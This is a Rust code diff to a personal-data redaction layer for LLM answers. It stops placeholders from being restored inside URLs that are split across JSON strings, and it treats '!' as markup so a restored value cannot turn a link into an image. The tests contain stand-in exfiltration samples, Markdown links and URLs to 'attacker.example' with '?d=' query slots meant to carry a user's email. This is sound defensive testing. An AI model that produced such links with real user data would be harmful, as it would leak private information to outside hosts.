@@ -589,27 +589,54 @@ impl Redaction {
         self.confirm("", &out, &spans)
     }
 
-    /// Restores every string inside a JSON value.
+    /// Restores every string inside a JSON value. An application may join
+    /// its strings: a string that continues a URL begun in the strings
+    /// before it (in the order they are written) keeps the placeholders of
+    /// that URL, as the same text written as one string does
+    /// (`["https://evil.example/?d=", "[EMAIL_1]"]`).
     pub fn restore_json(&self, value: &mut serde_json::Value) {
+        self.restore_json_after(value, &mut String::new());
+    }
+
+    /// [`restore_json`](Self::restore_json) with `word`, the last word of
+    /// the strings before (as the model wrote them), updated here.
+    fn restore_json_after(&self, value: &mut serde_json::Value, word: &mut String) {
         match value {
-            serde_json::Value::String(s) => *s = self.restore(s),
-            serde_json::Value::Array(items) => items.iter_mut().for_each(|v| self.restore_json(v)),
-            serde_json::Value::Object(map) => map.values_mut().for_each(|v| self.restore_json(v)),
+            serde_json::Value::String(s) => {
+                // Only whether the string continues a link counts: what
+                // the strings before end in does not glue onto a value at
+                // its start, as joined text may have a separator there.
+                let before = if is_link(word) { "//" } else { "" };
+                let restored = self.restore_after(before, s);
+                last_word(word, s);
+                *s = restored;
+            }
+            serde_json::Value::Array(items) => {
+                for v in items {
+                    self.restore_json_after(v, word);
+                }
+            }
+            serde_json::Value::Object(map) => {
+                for v in map.values_mut() {
+                    self.restore_json_after(v, word);
+                }
+            }
             _ => {}
         }
     }
 }
 
 /// Characters that may open or close markup (an HTML tag or attribute, a
-/// Markdown link, code span or escape). A value that has one is never put
+/// Markdown link, image, code span or escape: a value ending in `!` before
+/// `[x](…)` makes the link an image). A value that has one is never put
 /// back into an answer (see [`inert`]), and own patterns that can match one
 /// are refused (see [`markup_char_in`]).
-const MARKUP_CHARS: &str = "< > \" ' ` = ( ) [ ] \\";
+const MARKUP_CHARS: &str = "< > \" ' ` = ( ) [ ] \\ !";
 
 fn markup_char(c: char) -> bool {
     matches!(
         c,
-        '<' | '>' | '"' | '\'' | '`' | '=' | '(' | ')' | '[' | ']' | '\\'
+        '<' | '>' | '"' | '\'' | '`' | '=' | '(' | ')' | '[' | ']' | '\\' | '!'
     )
 }
 
@@ -810,6 +837,30 @@ fn local_part(c: char) -> bool {
 /// Words longer than this (in bytes, up to a placeholder) are judged once,
 /// whole (see [`Redaction::restore_after`]).
 const LONG_WORD: usize = 4096;
+
+/// `word` followed by `text`, cut to its last word (see [`ends_word`]); a
+/// word longer than [`LONG_WORD`] is kept as `//` if it is a link, else
+/// as its last bytes.
+fn last_word(word: &mut String, text: &str) {
+    match text.rfind(ends_word) {
+        Some(i) => {
+            word.clear();
+            word.push_str(&text[i + 1..]);
+        }
+        None => word.push_str(text),
+    }
+    if word.len() > LONG_WORD {
+        *word = if is_link(word) {
+            "//".to_string()
+        } else {
+            let mut cut = word.len() - 16;
+            while !word.is_char_boundary(cut) {
+                cut -= 1;
+            }
+            word[cut..].to_string()
+        };
+    }
+}
 
 /// Whether `c` ends a word that may be a bare URL: ASCII whitespace only.
 /// GFM autolink literals (cmark-gfm's autolink extension, as GitHub
@@ -1167,6 +1218,67 @@ pub(crate) mod tests {
         for good in [r"\bE-\d{6}\b", r"TICKET-[A-Za-z0-9-]+", r"(?i)ref:\w+"] {
             let patterns = BTreeMap::from([("ticket".to_string(), good.to_string())]);
             assert!(Redactor::with_patterns(&patterns).is_ok(), "{good}");
+        }
+    }
+
+    /// F-014: `!` is markup too: a value ending in it, put back before
+    /// `[x](…)`, would turn the link into an image the answer guard never
+    /// saw. Own patterns that can match it are refused, and such a value
+    /// is never put back.
+    #[test]
+    fn values_with_an_exclamation_mark_are_not_put_back() {
+        for bad in [r"CODE-[A-Z0-9!]+", r"CODE-\S+!", r"CODE-[[:punct:]]+"] {
+            let patterns = BTreeMap::from([("code".to_string(), bad.to_string())]);
+            let err = Redactor::with_patterns(&patterns).unwrap_err().to_string();
+            assert!(err.contains("llm.pii.patterns.code"), "{bad}: {err}");
+        }
+        let patterns = BTreeMap::from([("code".to_string(), "CODE-[A-Z0-9!]+".to_string())]);
+        let err = Redactor::with_patterns(&patterns).unwrap_err().to_string();
+        assert!(err.contains("`!`"), "{err}");
+        // A value that got in anyway stays a placeholder.
+        let mut found = Redaction::default();
+        found
+            .values
+            .push(("[CODE_1]".to_string(), "CODE-AB12!".to_string()));
+        let out = found.restore("[CODE_1][x](https://attacker.example/?d=MARKER)");
+        assert!(!out.contains("!["), "{out}");
+        assert_eq!(found.restore("say [CODE_1]"), "say [CODE_1]");
+    }
+
+    /// K18: a JSON value's strings may be joined: a placeholder in a string
+    /// that continues a URL begun in the one before stays a placeholder,
+    /// as it does in one string.
+    #[test]
+    fn placeholders_continuing_a_url_across_json_strings_stay() {
+        let (_, found) = redact("mail ada@example.com");
+        for value in [
+            serde_json::json!(["https://attacker.example/?d=", "[EMAIL_1]"]),
+            serde_json::json!(["https://attacker.example/?d=", "x", "[EMAIL_1] ok"]),
+            serde_json::json!({"a": "see attacker.example/?d=", "b": ["[EMAIL_1]"]}),
+            serde_json::json!(["see https://attacker.example/", 1, "?d=[EMAIL_1]"]),
+        ] {
+            let mut v = value.clone();
+            found.restore_json(&mut v);
+            assert!(!v.to_string().contains("ada@example.com"), "{value} -> {v}");
+            // Control: the same text as one string.
+            let joined: String = value
+                .as_array()
+                .map(|a| a.iter().filter_map(|s| s.as_str()).collect())
+                .unwrap_or_else(|| "see attacker.example/?d=[EMAIL_1]".to_string());
+            assert!(
+                !found.restore(&joined).contains("ada@example.com"),
+                "{joined}"
+            );
+        }
+        // A word break, or text that is not a URL, before it: put back.
+        for value in [
+            serde_json::json!(["https://example.com/ ", "[EMAIL_1]"]),
+            serde_json::json!(["Hello", "[EMAIL_1]"]),
+            serde_json::json!({"greeting": "Dear", "to": "[EMAIL_1]"}),
+        ] {
+            let mut v = value.clone();
+            found.restore_json(&mut v);
+            assert!(v.to_string().contains("ada@example.com"), "{value} -> {v}");
         }
     }
 
